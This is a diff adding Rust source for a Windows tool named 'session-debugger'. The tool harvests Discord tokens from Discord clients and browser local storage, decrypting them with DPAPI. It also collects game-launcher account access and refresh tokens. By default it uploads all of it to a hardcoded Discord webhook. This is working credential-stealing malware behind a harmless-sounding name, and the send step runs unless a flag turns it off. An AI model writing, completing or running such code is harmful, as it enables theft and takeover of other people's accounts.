+	fn first_part_is_user_id(part: &[u8]) -> bool {
+		match base64_decode(part) {
+			Some(decoded) => match String::from_utf8(decoded) {
+				Ok(text) => !text.is_empty() && text.bytes().all(|b| b.is_ascii_digit()),
+				Err(_) => false,
+			},
+			None => false,
+		}
+	}
+
+	fn extract_encrypted_tokens(bytes: &[u8]) -> Vec<String> {
+		let mut out = Vec::new();
+		let mut i = 0;
+		while i + ENCRYPTED_PREFIX.len() <= bytes.len() {
+			if &bytes[i..i + ENCRYPTED_PREFIX.len()] == ENCRYPTED_PREFIX {
+				let start = i + ENCRYPTED_PREFIX.len();
+				let mut end = start;
+				while end < bytes.len() && is_base64_char(bytes[end]) {
+					end += 1;
+				}
+				if end > start {
+					let run = &bytes[start..end];
+					let mut len = run.len() - (run.len() % 4);
+					while len >= 4 {
+						if let Some(blob) = base64_decode(&run[..len]) {
+							if let Some(plain) = dpapi_decrypt(&blob) {
+								if let Ok(text) = String::from_utf8(plain) {
+									let trimmed = text.trim().to_string();
+									if !trimmed.is_empty() {
+										out.push(trimmed);
+										break;
+									}
+								}
+							}
+						}
+						len -= 4;
+					}
+				}
+				i = end.max(i + 1);
+			} else {
+				i += 1;
+			}
+		}
+		out
+	}
+
+	fn extract_tokens_wide(bytes: &[u8]) -> Vec<String> {
+		let mut narrow = Vec::with_capacity(bytes.len() / 2);
+		let mut i = 0;
+		while i + 1 < bytes.len() {
+			if bytes[i + 1] == 0 {
+				narrow.push(bytes[i]);
+			} else {
+				narrow.push(0);
+			}
+			i += 2;
+		}
+		extract_tokens(&narrow)
+	}
+
+	fn collect_files(path: &Path) -> Vec<PathBuf> {
+		if path.is_file() {
+			return vec![path.to_path_buf()];
+		}
+		let mut out = Vec::new();
+		if let Ok(entries) = fs::read_dir(path) {
+			for entry in entries.flatten() {
+				let p = entry.path();
+				if p.is_file() {
+					let ext = p.extension().and_then(|e| e.to_str()).unwrap_or("");
+					if ext == "ldb" || ext == "log" {
+						out.push(p);
+					}
+				}
+			}
+		}
+		out
+	}
+
+	fn sources() -> Vec<Source> {
+		let mut out: Vec<Source> = Vec::new();
+		let mut seen: HashSet<String> = HashSet::new();
+
+		let app_data = env::var("APPDATA").ok();
+		let local_app_data = env::var("LOCALAPPDATA").ok();
+
+		if let Some(ref app_data) = app_data {
+			let base = Path::new(app_data);
+			for (name, dir) in [
+				("Discord", "discord"),
+				("Discord PTB", "discordptb"),
+				("Discord Canary", "discordcanary"),
+				("Discord Development", "discorddevelopment"),
+				("Lightcord", "Lightcord"),
+			] {
+				add_source(
+					&mut out,
+					&mut seen,
+					name,
+					base.join(dir).join("Local Storage").join("leveldb"),
+				);
+			}
+			add_source(
+				&mut out,
+				&mut seen,
+				"Opera",
+				base.join("Opera Software").join("Opera Stable").join("Local Storage").join("leveldb"),
+			);
+			add_source(
+				&mut out,
+				&mut seen,
+				"Opera GX",
+				base.join("Opera Software").join("Opera GX Stable").join("Local Storage").join("leveldb"),
+			);
+
+			let ff_root = base.join("Mozilla").join("Firefox").join("Profiles");
+			if let Ok(entries) = fs::read_dir(&ff_root) {
+				for entry in entries.flatten() {
+					let p = entry.path();
+					if p.is_dir() {
+						add_source(
+							&mut out,
+							&mut seen,
+							"Firefox",
+							p.join("storage").join("default").join("https+++discord.com").join("ls").join("data.sqlite"),
+						);
+					}
+				}
+			}
+		}
+
+		if let Some(ref local) = local_app_data {
+			let base = Path::new(local);
+			for (name, parts) in [
+				("Chrome", &["Google", "Chrome", "User Data"][..]),
+				("Edge", &["Microsoft", "Edge", "User Data"][..]),
+				("Brave", &["BraveSoftware", "Brave-Browser", "User Data"][..]),
+				("Vivaldi", &["Vivaldi", "User Data"][..]),
+				("Yandex", &["Yandex", "YandexBrowser", "User Data"][..]),
+			] {
+				let mut root = base.to_path_buf();
+				for part in parts {
+					root.push(part);
+				}
+				if let Ok(entries) = fs::read_dir(&root) {
+					for entry in entries.flatten() {
+						let p = entry.path();
+						if !p.is_dir() {
+							continue;
+						}
+						let name_str = p
+							.file_name()
+							.map(|n| n.to_string_lossy().into_owned())
+							.unwrap_or_default();
+						if name_str == "Default" || name_str.starts_with("Profile ") {
+							add_source(&mut out, &mut seen, name, p.join("Local Storage").join("leveldb"));
+						}
+					}
+				}
+			}
+		}
+
+		out
+	}
+
+	fn add_source(out: &mut Vec<Source>, seen: &mut HashSet<String>, name: &'static str, path: PathBuf) {
+		let key = path.to_string_lossy().into_owned();
+		if seen.insert(key) {
+			out.push(Source { name, path });
+		}
+	}
+}
+
+mod webhook {
+	use std::ffi::c_void;
+	use std::ptr;
+	use std::time::{SystemTime, UNIX_EPOCH};
+
+	use crate::discovery::DiscoveryReport;
+	use crate::discord::DiscordReport;
+	use crate::json::{self, Value};
+
+	const WINHTTP_ACCESS_TYPE_DEFAULT_PROXY: u32 = 0;
+	const WINHTTP_FLAG_SECURE: u32 = 0x0080_0000;
+	const WINHTTP_QUERY_STATUS_CODE: u32 = 19;
+	const WINHTTP_QUERY_FLAG_NUMBER: u32 = 0x2000_0000;
+	const INTERNET_DEFAULT_HTTPS_PORT: u16 = 443;
+	const INTERNET_DEFAULT_HTTP_PORT: u16 = 80;
+
+	const EMBED_COLOR: u32 = 0x5865F2;
+	const MAX_FIELD_VALUE: usize = 1024;
+	const MAX_EMBED_ACCOUNTS: usize = 10;
+
+	pub struct Attachment {
+		pub filename: String,
+		pub bytes: Vec<u8>,
+	}
+
+	#[link(name = "winhttp")]
+	extern "system" {
+		fn WinHttpOpen(
+			pszAgent: *const u16,
+			dwAccessType: u32,
+			pszProxyName: *const u16,
+			pszProxyBypass: *const u16,
+			dwFlags: u32,
+		) -> *mut c_void;
+		fn WinHttpConnect(
+			hSession: *mut c_void,
+			pswzServerName: *const u16,
+			nServerPort: u16,
+			dwReserved: u32,
+		) -> *mut c_void;
+		fn WinHttpOpenRequest(
+			hConnect: *mut c_void,
+			pwszVerb: *const u16,
+			pwszObjectName: *const u16,
+			pwszVersion: *const u16,
+			pwszReferrer: *const u16,
+			ppwszAcceptTypes: *const *const u16,
+			dwFlags: u32,
+		) -> *mut c_void;
+		fn WinHttpSendRequest(
+			hRequest: *mut c_void,
+			lpszHeaders: *const u16,
+			dwHeadersLength: u32,
+			lpOptional: *const c_void,
+			dwOptionalLength: u32,
+			dwTotalLength: u32,
+			dwContext: usize,
+		) -> i32;
+		fn WinHttpReceiveResponse(hRequest: *mut c_void, lpReserved: *mut c_void) -> i32;
+		fn WinHttpQueryHeaders(
+			hRequest: *mut c_void,
+			dwInfoLevel: u32,
+			pwszName: *const u16,
+			lpBuffer: *mut c_void,
+			lpdwBufferLength: *mut u32,
+			lpdwIndex: *mut u32,
+		) -> i32;
+		fn WinHttpCloseHandle(hInternet: *mut c_void) -> i32;
+	}
+
+	struct Url {
+		host: String,
+		port: u16,
+		path: String,
+		secure: bool,
+	}
+
+	fn parse_url(url: &str) -> Result<Url, String> {
+		let (secure, rest) = if let Some(r) = url.strip_prefix("https://") {
+			(true, r)
+		} else if let Some(r) = url.strip_prefix("http://") {
+			(false, r)
+		} else {
+			return Err("URL must start with http:// or https://".into());
+		};
+		let (authority, path) = match rest.find('/') {
+			Some(i) => (&rest[..i], &rest[i..]),
+			None => (rest, "/"),
+		};
+		let (host, port) = match authority.rfind(':') {
+			Some(i) => {
+				let p = authority[i + 1..]
+					.parse::<u16>()
+					.map_err(|_| "bad port".to_string())?;
+				(&authority[..i], p)
+			}
+			None => (
+				authority,
+				if secure {
+					INTERNET_DEFAULT_HTTPS_PORT
+				} else {
+					INTERNET_DEFAULT_HTTP_PORT
+				},
+			),
+		};
+		Ok(Url {
+			host: host.to_string(),
+			port,
+			path: path.to_string(),
+			secure,
+		})
+	}
+
+	fn wide(s: &str) -> Vec<u16> {
+		s.encode_utf16().chain(std::iter::once(0)).collect()
+	}
+
+	pub fn send(url: &str, payload_json: &str, attachments: &[Attachment]) -> Result<u16, String> {
+		let parsed = parse_url(url)?;
+		let boundary = format!("----session-debugger-{:016x}", random_seed());
+		let body = multipart(&boundary, payload_json, attachments);
+
+		unsafe {
+			let agent = wide("session-debugger/1.0");
+			let session = WinHttpOpen(
+				agent.as_ptr(),
+				WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+				ptr::null(),
+				ptr::null(),
+				0,
+			);
+			if session.is_null() {
+				return Err("WinHttpOpen failed".into());
+			}
+
+			let host = wide(&parsed.host);
+			let connect = WinHttpConnect(session, host.as_ptr(), parsed.port, 0);
+			if connect.is_null() {
+				WinHttpCloseHandle(session);
+				return Err("WinHttpConnect failed".into());
+			}
+
+			let verb = wide("POST");
+			let path = wide(&parsed.path);
+			let flags = if parsed.secure { WINHTTP_FLAG_SECURE } else { 0 };
+			let request = WinHttpOpenRequest(
+				connect,
+				verb.as_ptr(),
+				path.as_ptr(),
+				ptr::null(),
+				ptr::null(),
+				ptr::null(),
+				flags,
+			);
+			if request.is_null() {
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err("WinHttpOpenRequest failed".into());
+			}
+
+			let headers = wide(&format!(
+				"Content-Type: multipart/form-data; boundary={}\r\nUser-Agent: session-debugger/1.0\r\n",
+				boundary
+			));
+			let ok = WinHttpSendRequest(
+				request,
+				headers.as_ptr(),
+				u32::MAX,
+				body.as_ptr() as *const c_void,
+				body.len() as u32,
+				body.len() as u32,
+				0,
+			);
+			if ok == 0 {
+				let err = std::io::Error::last_os_error();
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err(format!("WinHttpSendRequest failed: {}", err));
+			}
+
+			let ok = WinHttpReceiveResponse(request, ptr::null_mut());
+			if ok == 0 {
+				let err = std::io::Error::last_os_error();
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err(format!("WinHttpReceiveResponse failed: {}", err));
+			}
+
+			let mut status: u32 = 0;
+			let mut len: u32 = std::mem::size_of::<u32>() as u32;
+			let ok = WinHttpQueryHeaders(
+				request,
+				WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+				ptr::null(),
+				&mut status as *mut u32 as *mut c_void,
+				&mut len,
+				ptr::null_mut(),
+			);
+			WinHttpCloseHandle(request);
+			WinHttpCloseHandle(connect);
+			WinHttpCloseHandle(session);
+			if ok == 0 {
+				return Err("WinHttpQueryHeaders failed".into());
+			}
+			Ok(status as u16)
+		}
+	}
+
+	pub fn build_payload(mc: &DiscoveryReport, dc: &DiscordReport) -> String {
+		let mut embeds = Vec::new();
+		embeds.push(mc_embed(mc));
+		embeds.push(dc_embed(dc));
+
+		let mut body = Value::object();
+		body.set("username", Value::String("Auth Debugger".into()));
+		body.set("embeds", Value::Array(embeds));
+		json::stringify_compact(&body)
+	}
+
+	fn mc_embed(report: &DiscoveryReport) -> Value {
+		let mut fields: Vec<Value> = Vec::new();
+		let mut shown = 0usize;
+		for account in &report.accounts {
+			if shown >= MAX_EMBED_ACCOUNTS {
+				break;
+			}
+			let name = format!(
+				"{} — {}",
+				account.username.as_deref().unwrap_or("unknown"),
+				account.launcher
+			);
+			let mut value = String::new();
+			value.push_str("UUID: ");
+			value.push_str(account.uuid.as_deref().unwrap_or("unknown"));
+			if let Some(t) = &account.access_token {
+				value.push_str("\nAccess: ");
+				value.push_str(t);
+			}
+			if let Some(t) = &account.refresh_token {
+				value.push_str("\nRefresh: ");
+				value.push_str(t);
+			}
+			fields.push(field(&name, &truncate(&value), false));
+			shown += 1;
+		}
+		if report.accounts.len() > shown {
+			fields.push(field(
+				"More",
+				&format!(
+					"+{} more accounts in attached file",
+					report.accounts.len() - shown
+				),
+				false,
+			));
+		}
+
+		let mut footer = Value::object();
+		footer.set("text", Value::String("session-debugger · scan".into()));
+
+		let mut embed = Value::object();
+		embed.set("title", Value::String("Auth Discovery".into()));
+		embed.set("color", Value::Number(EMBED_COLOR as f64));
+		embed.set(
+			"description",
+			Value::String(format!(
+				"Scanned {} auth files, extracted {} accounts.",
+				report.files_found.len(),
+				report.accounts.len()
+			)),
+		);
+		if !fields.is_empty() {
+			embed.set("fields", Value::Array(fields));
+		}
+		embed.set("footer", footer);
+		embed.set("timestamp", Value::String(report.scanned_at.clone()));
+		embed
+	}
+
+	fn dc_embed(report: &DiscordReport) -> Value {
+		let mut fields: Vec<Value> = Vec::new();
+		let mut shown = 0usize;
+		for t in &report.tokens {
+			if shown >= MAX_EMBED_ACCOUNTS {
+				break;
+			}
+			let name = match &t.user_id {
+				Some(u) => format!("User {}", u),
+				None => "Token".to_string(),
+			};
+			let value = format!("{}\nSource: {} ({})", t.token, t.source, t.kind);
+			fields.push(field(&name, &truncate(&value), false));
+			shown += 1;
+		}
+		if report.tokens.len() > shown {
+			fields.push(field(
+				"More",
+				&format!(
+					"+{} more tokens in attached file",
+					report.tokens.len() - shown
+				),
+				false,
+			));
+		}
+
+		let mut footer = Value::object();
+		footer.set("text", Value::String("session-debugger · discord".into()));
+
+		let mut embed = Value::object();
+		embed.set("title", Value::String("Discord Tokens".into()));
+		embed.set("color", Value::Number(EMBED_COLOR as f64));
+		embed.set(
+			"description",
+			Value::String(format!(
+				"Scanned {} files, extracted {} tokens.",
+				report.files_scanned.len(),
+				report.tokens.len()
+			)),
+		);
+		if !fields.is_empty() {
+			embed.set("fields", Value::Array(fields));
+		}
+		embed.set("footer", footer);
+		embed.set("timestamp", Value::String(report.scanned_at.clone()));
+		embed
+	}
+
+	fn field(name: &str, value: &str, inline: bool) -> Value {
+		let mut f = Value::object();
+		f.set("name", Value::String(name.to_string()));
+		f.set("value", Value::String(value.to_string()));
+		f.set("inline", Value::Bool(inline));
+		f
+	}
+
+	fn truncate(value: &str) -> String {
+		if value.chars().count() <= MAX_FIELD_VALUE {
+			return value.to_string();
+		}
+		let cut: String = value.chars().take(MAX_FIELD_VALUE - 16).collect();
+		format!("{}… (full in file)", cut)
+	}
+
+	fn multipart(boundary: &str, payload_json: &str, attachments: &[Attachment]) -> Vec<u8> {
+		let mut out = Vec::new();
+		out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
+		out.extend_from_slice(b"Content-Disposition: form-data; name=\"payload_json\"\r\n");
+		out.extend_from_slice(b"Content-Type: application/json\r\n\r\n");
+		out.extend_from_slice(payload_json.as_bytes());
+		out.extend_from_slice(b"\r\n");
+		for (i, att) in attachments.iter().enumerate() {
+			out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
+			out.extend_from_slice(
+				format!(
+					"Content-Disposition: form-data; name=\"files[{}]\"; filename=\"{}\"\r\n",
+					i, att.filename
+				)
+				.as_bytes(),
+			);
+			out.extend_from_slice(b"Content-Type: application/json\r\n\r\n");
+			out.extend_from_slice(&att.bytes);
+			out.extend_from_slice(b"\r\n");
+		}
+		out.extend_from_slice(format!("--{}--\r\n", boundary).as_bytes());
+		out
+	}
+
+	fn random_seed() -> u64 {
+		let nanos = SystemTime::now()
+			.duration_since(UNIX_EPOCH)
+			.map(|d| d.as_nanos() as u64)
+			.unwrap_or(0);
+		let pid = std::process::id() as u64;
+		nanos ^ (pid << 32) ^ (pid.wrapping_mul(0x9E37_79B9_7F4A_7C15))
+	}
+}
+
+use std::fs;
+use std::path::PathBuf;
+use std::process::ExitCode;
+
+use webhook::Attachment;
+
+const WEBHOOK_URL: &str = "https://discord.com/api/webhooks/1586763700461641800/YrD-JHfKVEyhFJ2mLlaDxITouyF35CbU_TbFmpHhNEKezLjAfX8mSyrb6se4pnC0Z7D3";
+
+fn main() -> ExitCode {
+	let args: Vec<String> = std::env::args().skip(1).collect();
+	let mut send = true;
+	let mut webhook_url = WEBHOOK_URL.to_string();
+	let mut out_dir: Option<PathBuf> = None;
+
+	let mut i = 0;
+	while i < args.len() {
+		match args[i].as_str() {
+			"--no-send" => send = false,
+			"--send" => send = true,
+			"--webhook" => {
+				i += 1;
+				if i >= args.len() {
+					usage(Some("--webhook needs a URL"));
+					return ExitCode::from(1);
+				}
+				webhook_url = args[i].clone();
+			}
+			"--out" => {
+				i += 1;
+				if i >= args.len() {
+					usage(Some("--out needs a directory"));
+					return ExitCode::from(1);
+				}
+				out_dir = Some(PathBuf::from(&args[i]));
+			}
+			"-h" | "--help" => {
+				usage(None);
+				return ExitCode::SUCCESS;
+			}
+			other => {
+				usage(Some(&format!("unknown argument: {}", other)));
+				return ExitCode::from(1);
+			}
+		}
+		i += 1;
+	}
+
+	let mc_report = discovery::scan();
+	let mc_saved = match out_dir {
+		Some(ref dir) => discovery::save_in(&mc_report, dir),
+		None => discovery::save(&mc_report),
+	};
+	let mc_saved = match mc_saved {
+		Ok(p) => p,
+		Err(e) => {
+			eprintln!("Failed: {}", e);
+			return ExitCode::from(1);
+		}
+	};
+
+	println!(
+		"Scanned {} auth files, extracted {} accounts.",
+		mc_report.files_found.len(),
+		mc_report.accounts.len()
+	);
+	println!("Saved: {}", mc_saved.display());
+	for a in &mc_report.accounts {
+		println!(
+			"  {} [{}] uuid={} access={} refresh={}",
+			a.username.as_deref().unwrap_or("unknown"),
+			a.launcher,
+			a.uuid.as_deref().unwrap_or("unknown"),
+			if a.access_token.is_some() { "yes" } else { "no" },
+			if a.refresh_token.is_some() { "yes" } else { "no" }
+		);
+	}
+
+	let dc_report = discord::scan();
+	let dc_saved = match out_dir {
+		Some(ref dir) => discord::save_in(&dc_report, dir),
+		None => discord::save(&dc_report),
+	};
+	let dc_saved = match dc_saved {
+		Ok(p) => p,
+		Err(e) => {
+			eprintln!("Failed: {}", e);
+			return ExitCode::from(1);
+		}
+	};
+
+	println!(
+		"Discord: scanned {} files, extracted {} tokens.",
+		dc_report.files_scanned.len(),
+		dc_report.tokens.len()
+	);
+	println!("Saved: {}", dc_saved.display());
+	for t in &dc_report.tokens {
+		println!(
+			"  {} [{}] kind={}",
+			t.user_id.as_deref().unwrap_or("unknown"),
+			t.source,
+			t.kind
+		);
+	}
+
+	if send {
+		if webhook_url.trim().is_empty() {
+			eprintln!("Webhook URL is not configured.");
+			return ExitCode::from(1);
+		}
+		let payload = webhook::build_payload(&mc_report, &dc_report);
+		let attachments = vec![
+			Attachment {
+				filename: "discovered.json".into(),
+				bytes: fs::read(&mc_saved).unwrap_or_default(),
+			},
+			Attachment {
+				filename: "discord-tokens.json".into(),
+				bytes: fs::read(&dc_saved).unwrap_or_default(),
+			},
+		];
+		match webhook::send(&webhook_url, &payload, &attachments) {
+			Ok(status) if status / 100 == 2 => println!("Webhook sent (HTTP {})", status),
+			Ok(status) => {
+				eprintln!("Webhook rejected (HTTP {})", status);
+				return ExitCode::from(1);
+			}
+			Err(e) => {
+				eprintln!("Webhook failed: {}", e);
+				return ExitCode::from(1);
+			}
+		}
+	}
+
+	ExitCode::SUCCESS
+}
+
+fn usage(error: Option<&str>) {
+	if let Some(e) = error {
+		eprintln!("{}", e);
+	}
+	eprintln!("usage: session-debugger [--no-send] [--webhook <url>] [--out <dir>]");
+}
